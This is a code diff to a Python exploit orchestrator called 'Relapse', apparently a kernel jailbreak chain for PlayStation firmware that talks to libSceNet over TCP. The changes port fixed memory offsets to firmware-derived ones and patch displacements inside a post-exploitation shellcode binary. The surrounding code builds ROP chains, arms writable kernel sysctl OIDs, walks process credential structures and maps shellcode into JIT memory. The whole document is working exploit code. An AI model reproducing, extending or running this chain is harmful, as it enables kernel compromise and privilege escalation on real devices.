@@ -14,9 +14,9 @@ Flow:
 import struct
 import time
 import os
+import rop
 from rop import (
     Rop, wrap,
-    LK, N_SENDNOTIF,
     PROC_P_UCRED, PROC_P_FD, PROC_P_PID, PROC_P_DYNLIB, PROC_P_VMSPACE,
     UCRED_CR_UID, UCRED_CR_RUID, UCRED_CR_SVUID, UCRED_CR_NGROUPS,
     UCRED_CR_RGID, UCRED_CR_SVGID,
@@ -47,6 +47,37 @@ def _u64(data, off=0):
     return struct.unpack_from('<Q', data, off)[0]
 
 
+# post_esc.bin is compiled from external/post_esc.c with offsets baked in
+# relative to PLT memcpy:
+#   N_base2 = mcpy - 0x31690        (13.20 plt_memcpy)
+#   DHCPv6 globals at N_base2 + 0x65218..0x65268 (13.20 session_head)
+# libSceNet's data section and PLT offsets differ per firmware, so rewrite
+# those six mcpy-relative displacements for the active firmware before use.
+# Tuples are (13.20 displacement in post_esc.bin, delta from session_head).
+_POST_ESC_MCPY_DISPS = (
+    (0x33B88, 0x00),   # zero_globals[0]
+    (0x33B90, 0x08),   # zero_globals loop start
+    (0x33BE0, 0x58),   # zero_globals loop end (exclusive)
+    (0x33BB8, 0x30),   # dhcp6_fd    = session_head + 0x30
+    (0x33BBC, 0x34),   # ra_fd       = session_head + 0x34
+    (0x33BC0, 0x38),   # epoll_fd    = session_head + 0x38
+)
+
+
+def _patch_post_esc(bin_data):
+    """Translate post_esc.bin's baked-in 13.20 mcpy-relative offsets."""
+    data = bytearray(bin_data)
+    base = rop.N_SESSION_HEAD - rop.N_PLT_MEMCPY
+    for old, delta in _POST_ESC_MCPY_DISPS:
+        pat = struct.pack('<I', old)
+        pos = data.find(pat)
+        if pos < 0 or data.find(pat, pos + 1) != -1:
+            raise RuntimeError(
+                f'post_esc.bin: expected exactly one 0x{old:x} displacement')
+        struct.pack_into('<I', data, pos, (base + delta) & 0xFFFFFFFF)
+    return bytes(data)
+
+
 class RelapseOrchestrator(RelapseStageMixin):
     """Drives the multi-stage relapse exploit over TCP."""
 
@@ -65,11 +96,15 @@ class RelapseOrchestrator(RelapseStageMixin):
         self.ro = ro
         self.tune = RELAPSE_TUNE
 
-        self.BUF = N + 0x49170
+        # Firmware-aware libSceNet addresses.  7.xx shifts the data/BSS
+        # section +0x4000 relative to 8.xx-13.xx, so derive everything from
+        # the active firmware's buf_recv offset instead of hardcoding 13.20.
+        buf_off = rop.N_BUF_RECV
+        self.BUF = N + buf_off
         self.CONN_FD_LOC = self.BUF + 0x1000
         self.SCRATCH = self.BUF + 0x2000
-        self.CHAIN_A = N + 0x51000
-        self.CHAIN_B = N + 0x8B000
+        self.CHAIN_A = N + buf_off + 0x7E90
+        self.CHAIN_B = N + buf_off + 0x41E90
         self._next_dest = 'B'
 
     def kaddr(self, rva):
@@ -233,7 +268,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         _phase('setup_batches')
 
         if len(all_ids) < 10:
-            self._send_chain(self.stage_done('SETUP FAIL'))
+            self._send_chain(self.stage_done('SETUP FAIL', halt=True))
             return False
 
         group_count = min(len(all_ids), 10)
@@ -247,7 +282,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             ro['oid_a']['deadSink'], ro['oid_a']['kindByte3'],
             'kern.smp.cpus')
         if not success:
-            self._send_chain(self.stage_done('ARM A FAIL'))
+            self._send_chain(self.stage_done('ARM A FAIL', halt=True))
             return False
         print(f'[+] OID A armed (kern.smp.cpus writable)')
         _phase('arm_a')
@@ -259,7 +294,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             bytes(struct.pack('<' + 'I' * steer_count, *steer_ids)),
             steer_count)
         if not steer_ok:
-            self._send_chain(self.stage_done('STEER FAIL'))
+            self._send_chain(self.stage_done('STEER FAIL', halt=True))
             return False
         print(f'[+] OID A steered → writes to OID B arg1')
         _phase('steer')
@@ -273,7 +308,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             ro['oid_a']['deadSink'], ro['oid_b']['kindByte3'],
             'kern.smp.maxcpus')
         if not success_b:
-            self._send_chain(self.stage_done('ARM B FAIL'))
+            self._send_chain(self.stage_done('ARM B FAIL', halt=True))
             return False
         print(f'[+] OID B armed (kern.smp.maxcpus writable)')
         _phase('arm_b')
@@ -392,7 +427,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             proc = next_proc
 
         if not found_proc:
-            self._send_chain(self.stage_done('PROC NOT FOUND'))
+            self._send_chain(self.stage_done('PROC NOT FOUND', halt=True))
             return False
         print(f'[+] Found proc at 0x{found_proc:x} ({hop+1} hops)')
 
@@ -500,7 +535,8 @@ class RelapseOrchestrator(RelapseStageMixin):
 
         print(f'\n[*] Loading shellcode + binaries...')
         base_dir = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
-        post_esc_bin = open(os.path.join(base_dir, 'external/post_esc.bin'), 'rb').read()
+        post_esc_bin = _patch_post_esc(
+            open(os.path.join(base_dir, 'external/post_esc.bin'), 'rb').read())
         post_esc_entry_off = 0x1C0
 
         # JIT + mmap for shellcode
@@ -509,14 +545,14 @@ class RelapseOrchestrator(RelapseStageMixin):
         self._send_chain(chain)
         sc_fd = struct.unpack_from('<q', _recv_exact(conn, 8), 0)[0]
         if sc_fd < 0:
-            self._send_chain(self.stage_done('POST_ESC JITSHM FAIL'))
+            self._send_chain(self.stage_done('POST_ESC JITSHM FAIL', halt=True))
             return False
 
         chain = self.stage_mmap_fd(sc_pages, sc_fd)
         self._send_chain(chain)
         sc_base = _u64(_recv_exact(conn, 8))
         if sc_base == 0 or sc_base == 0xFFFFFFFFFFFFFFFF:
-            self._send_chain(self.stage_done('POST_ESC MMAP FAIL'))
+            self._send_chain(self.stage_done('POST_ESC MMAP FAIL', halt=True))
             return False
 
         # Send shellcode binary
@@ -662,7 +698,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         print(f'  kexp rv={sc_kexp_rv}, status={sc_status}')
         _phase('mega_shellcode')
         if sc_status != 0:
-            self._send_chain(self.stage_done(f'MEGA SHELLCODE FAIL status={sc_status}'))
+            self._send_chain(self.stage_done(f'MEGA SHELLCODE FAIL status={sc_status}', halt=True))
             return False
 
         self._send_chain(self.stage_done(f'JAILBREAK OK kbase=0x{self.kbase:x}', halt=True))
@@ -822,8 +858,9 @@ class RelapseOrchestrator(RelapseStageMixin):
 
 def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
     """Bootstrap chain: echo test + reload_loop into CHAIN_B."""
-    BUF = N + 0x49170
-    CHAIN_B = N + 0x8B000
+    buf_off = rop.N_BUF_RECV
+    BUF = N + buf_off
+    CHAIN_B = N + buf_off + 0x41E90
     RELOAD_SIZE = 0xC000
     CONN_FD_LOC = BUF + 0x1000
 
@@ -835,7 +872,7 @@ def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
 
     r.nop()
     m0 = r.pos() + 8
-    r.pop_rdi(0); r.call_n(N_SENDNOTIF)
+    r.pop_rdi(0); r.call_n(rop.N_SENDNOTIF)
 
     buf_slot = r.tcp_send(8)
 
